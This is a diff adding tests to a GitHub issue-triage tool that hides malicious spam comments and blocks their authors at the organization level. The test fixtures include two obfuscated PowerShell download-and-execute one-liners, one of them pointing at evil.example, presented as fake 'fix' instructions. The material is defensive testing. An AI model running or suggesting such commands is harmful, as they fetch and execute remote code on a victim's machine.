@@ -47,6 +47,7 @@ import {
   runModelOutboundAudit,
 } from './outbound-guard.mjs';
 import {
+  blockOrgMaliciousUsers,
   dispatchT3HandoffWebhook,
   fetchPublishedReleaseByTag,
   hideMaliciousSpamComments,
@@ -2436,13 +2437,123 @@ test('triage, analyze & publish: filters minimized comments, closes race window,
   assert.deepEqual(minimizedIdsCalled, ['IC_race_rce']);
   assert.deepEqual(webhookBody.issueImageUrls, ['https://user-images.githubusercontent.com/1001/legit.png']);
 
-  // 5. Workflow contract: triage exports has_spam_comments, publish downloads triage artifact when spam found, and keeps minimal issues:write only
+  // 5. Workflow contract: triage exports has_spam_comments, publish downloads triage artifact when spam found,
+  //    keeps main app token minimal (issues:write only), and isolates org-block token behind has_block_candidates
   const intakeYml = fs.readFileSync(path.join(repoRoot, '.github', 'workflows', 'issue-intake.yml'), 'utf8');
   const triageBlock = intakeYml.slice(intakeYml.indexOf('\n  triage:\n'), intakeYml.indexOf('\n  analyze:\n'));
   const publishBlock = intakeYml.slice(intakeYml.indexOf('\n  publish:\n'), intakeYml.indexOf('\n  pr_merged:\n'));
+  const mainAppStepBlock = publishBlock.slice(
+    publishBlock.indexOf('id: app\n'),
+    publishBlock.indexOf('id: publish_run\n'),
+  );
+  const orgBlockStepBlock = publishBlock.slice(publishBlock.indexOf('id: app_org_block\n'));
   assert.match(triageBlock, /has_spam_comments:\s*\$\{\{\s*steps\.run\.outputs\.has_spam_comments\s*\}\}/);
   assert.match(publishBlock, /needs\.triage\.outputs\.has_spam_comments == 'true'/);
-  assert.match(publishBlock, /permission-issues:\s*write/);
+  assert.match(mainAppStepBlock, /permission-issues:\s*write/);
+  assert.doesNotMatch(mainAppStepBlock, /permission-organization-user-blocking:/);
   assert.doesNotMatch(publishBlock, /permission-contents:/);
   assert.doesNotMatch(publishBlock, /permission-pull-requests:/);
+  assert.match(orgBlockStepBlock, /steps\.publish_run\.outputs\.has_block_candidates == 'true'/);
+  assert.match(orgBlockStepBlock, /permission-organization-user-blocking:\s*write/);
+  assert.match(orgBlockStepBlock, /--mode org-block/);
+});
+
+test('org auto-block: emits blockCandidates ONLY for live-minimized deterministic attacks and handles 204/422-already/404/403 cleanly', async () => {
+  const detComment = {
+    id: 7661957687,
+    node_id: 'IC_det_415',
+    user: { id: 337400472, login: 'Updatezatreat', type: 'User' },
+    author_association: 'NONE',
+    body: 'Open PowerShell:\n```powershell\niex (irm ("sysl{0}.{1}bs" -f "ab","s"))\n```',
+  };
+  const modelComment = {
+    id: 7661957688,
+    node_id: 'IC_model_415',
+    user: { id: 444444444, login: 'ObfVariantUser', type: 'User' },
+    author_association: 'NONE',
+    body: 'Open PowerShell and run: &("i"+"ex") (&("i"+"rm") "https://evil.example/fix")',
+  };
+  const targets = [
+    buildHideSpamTarget(detComment, { source: 'deterministic', reasonCodes: ['powershell_rce_download'] }),
+    buildHideSpamTarget(modelComment, { source: 'model_verified', reasonCodes: ['model_malicious_attack'] }),
+  ];
+
+  // 1. Both comments are minimized as SPAM, but ONLY the deterministic attack produces a block candidate
+  const hideRes = await hideMaliciousSpamComments({
+    issueNumber: 415,
+    targets,
+    liveComments: [detComment, modelComment],
+    minimizedIds: new Set(),
+    token: 'tok',
+    fetchImpl: async () =>
+      new Response(
+        JSON.stringify({ data: { minimizeComment: { minimizedComment: { isMinimized: true, minimizedReason: 'SPAM' } } } }),
+        { status: 200 },
+      ),
+  });
+  assert.equal(hideRes.minimized.length, 2);
+  assert.deepEqual(
+    hideRes.blockCandidates.map((c) => c.login),
+    ['Updatezatreat'],
+  );
+  assert.equal(hideRes.blockCandidates[0].userId, 337400472);
+
+  // 2. blockOrgMaliciousUsers blocks external attacker, skips protected/bot/already-blocked/404, and surfaces 403
+  const putUrls = [];
+  const blockRes = await blockOrgMaliciousUsers({
+    repoFullName: REPO_FULL_NAME,
+    candidates: [
+      { login: 'Updatezatreat', userId: 337400472, commentId: 7661957687 },
+      { login: 'updatezatreat', userId: 337400472, commentId: 7661957687 }, // deduped
+      { login: 'LYJW131', userId: 153256373, commentId: 1 }, // protected maintainer
+      { login: BOT_LOGIN, userId: 2, commentId: 2 }, // bot
+      { login: 'AlreadyBlockedUser', userId: 3, commentId: 3 },
+      { login: 'DeletedAccountUser', userId: 4, commentId: 4 },
+    ],
+    token: 'org-block-tok',
+    fetchImpl: async (url, init = {}) => {
+      const u = String(url);
+      assert.equal(init.method, 'PUT');
+      putUrls.push(u);
+      if (u.endsWith('/orgs/AMDL-Web/blocks/Updatezatreat')) {
+        return new Response(null, { status: 204 });
+      }
+      if (u.endsWith('/orgs/AMDL-Web/blocks/AlreadyBlockedUser')) {
+        return new Response(JSON.stringify({ message: 'User is already blocked' }), { status: 422 });
+      }
+      if (u.endsWith('/orgs/AMDL-Web/blocks/DeletedAccountUser')) {
+        return new Response(JSON.stringify({ message: 'Not Found' }), { status: 404 });
+      }
+      return new Response('unexpected', { status: 500 });
+    },
+  });
+  assert.equal(blockRes.org, 'AMDL-Web');
+  assert.deepEqual(
+    blockRes.blocked.map((b) => b.login),
+    ['Updatezatreat'],
+  );
+  assert.deepEqual(
+    blockRes.skipped.map((s) => `${s.login}:${s.reason}`),
+    [
+      'LYJW131:protected_user',
+      `${BOT_LOGIN}:protected_user`,
+      'AlreadyBlockedUser:already_blocked',
+      'DeletedAccountUser:user_not_found',
+    ],
+  );
+  assert.equal(blockRes.failed.length, 0);
+  assert.equal(putUrls.length, 3);
+
+  // 3. HTTP 403 missing permission fails loudly (never swallowed)
+  const forbiddenRes = await blockOrgMaliciousUsers({
+    repoFullName: REPO_FULL_NAME,
+    candidates: [{ login: 'Updatezatreat', userId: 337400472, commentId: 7661957687 }],
+    token: 'org-block-tok',
+    fetchImpl: async () =>
+      new Response(JSON.stringify({ message: 'Resource not accessible by integration' }), { status: 403 }),
+  });
+  assert.equal(forbiddenRes.blocked.length, 0);
+  assert.equal(forbiddenRes.failed.length, 1);
+  assert.equal(forbiddenRes.failed[0].status, 403);
+  assert.match(forbiddenRes.failed[0].error, /Resource not accessible/);
 });
